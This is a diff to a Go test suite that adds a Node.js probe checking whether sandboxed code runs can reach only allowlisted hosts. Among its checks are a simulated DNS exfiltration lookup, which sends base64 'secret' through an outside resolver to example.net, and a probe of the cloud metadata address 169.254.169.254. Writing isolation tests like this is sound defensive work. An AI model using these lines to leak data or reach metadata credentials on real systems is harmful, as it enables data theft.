@@ -13,10 +13,25 @@ import (
 // dependencies, so an environment build tests the pipeline, not PyPI.
 const runExtensionRequirements = "six==1.17.0 --hash=sha256:4721f391ed90541fddacab5acf947aa0d3dc7d27b2e1e8eda2be8970586c3274\n"
 
+// runNetworkProbe reports what the guest reached: names that resolve, URLs that
+// answer and ports that accept. "leak" asks an outside resolver for a name the
+// run did not list, which is how code would smuggle data out over DNS.
+const runNetworkProbe = `import net from 'node:net'; import dns from 'node:dns/promises';
+const tcp = ([host, port]) => new Promise(done => { const s = net.connect({host, port, timeout: 3000});
+  s.on('connect', () => { s.destroy(); done(true); }); s.on('timeout', () => { s.destroy(); done(false); }); s.on('error', () => done(false)); });
+const web = url => fetch(url, {signal: AbortSignal.timeout(8000)}).then(() => true, () => false);
+const outside = new dns.Resolver({timeout: 3000, tries: 1}); outside.setServers(['8.8.8.8']);
+const checks = {
+  https: () => web('https://example.com/'), http: () => web('http://example.com/'),
+  other_host: () => web('https://example.org/'), leak: () => outside.resolve4('c2VjcmV0.example.net').then(() => true, () => false),
+  ssh: () => tcp(['example.com', 22]), smtp: () => tcp(['example.com', 25]),
+  raw_address: () => tcp(['1.1.1.1', 443]), metadata: () => tcp(['169.254.169.254', 80])};
+export default async () => Object.fromEntries(await Promise.all(Object.entries(checks).map(async ([name, check]) => [name, await check()])));`
+
 // TestRunExtensions is a customer using what a target offers beyond a plain
 // `gregale run`: NumPy and pandas, stored files with JSON Schema contracts,
-// the five-minute class and their own locked packages. Each is switched on
-// separately, so each check skips while `runs capabilities` does not offer it.
+// the five-minute class, named hosts the code may reach and their own locked
+// packages. Each is switched on separately, so each check skips while `runs capabilities` does not offer it.
 func TestRunExtensions(t *testing.T) {
 	tg := needs(t, tierFull, true)
 	s := newStory(t)
@@ -118,6 +133,35 @@ func TestRunExtensions(t *testing.T) {
 		if str(doc, "status") != "succeeded" || str(doc, "result") != "finished" {
 			t.Fatalf("a %d s run = %s", seconds, compact(doc))
 		}
+	})
+
+	s.check("named_hosts", func(t *testing.T) {
+		offered := false
+		for _, mode := range asList(field(caps, "network_modes")) {
+			offered = offered || mode == "allowlist"
+		}
+		if !offered {
+			t.Skip("the target does not offer runs that name the hosts they reach")
+		}
+		probe := func(t *testing.T, want map[string]bool, flags ...string) map[string]any {
+			args := append([]string{"run", "--runtime", "node24", "--timeout-ms", "30000", "--source", runNetworkProbe, "--wait"}, flags...)
+			doc := object(t, tg.ok(t, 3*time.Minute, args...).stdout)
+			got, _ := field(doc, "result").(map[string]any)
+			if str(doc, "status") != "succeeded" || len(got) != 8 {
+				t.Fatalf("network probe run = %s", compact(doc))
+			}
+			for name, reached := range got {
+				if reached != want[name] {
+					t.Errorf("with %v the run reached %s = %v, want %v", flags, name, reached, want[name])
+				}
+			}
+			return doc
+		}
+		doc := probe(t, map[string]bool{"https": true, "http": true}, "--allow-host", "example.com")
+		if str(doc, "network.mode") != "allowlist" || compact(field(doc, "network.allow")) != `["example.com"]` {
+			t.Errorf("receipt network = %s, want example.com only", compact(field(doc, "network")))
+		}
+		probe(t, nil) // naming no host still means no network
 	})
 
 	s.check("own_packages", func(t *testing.T) {
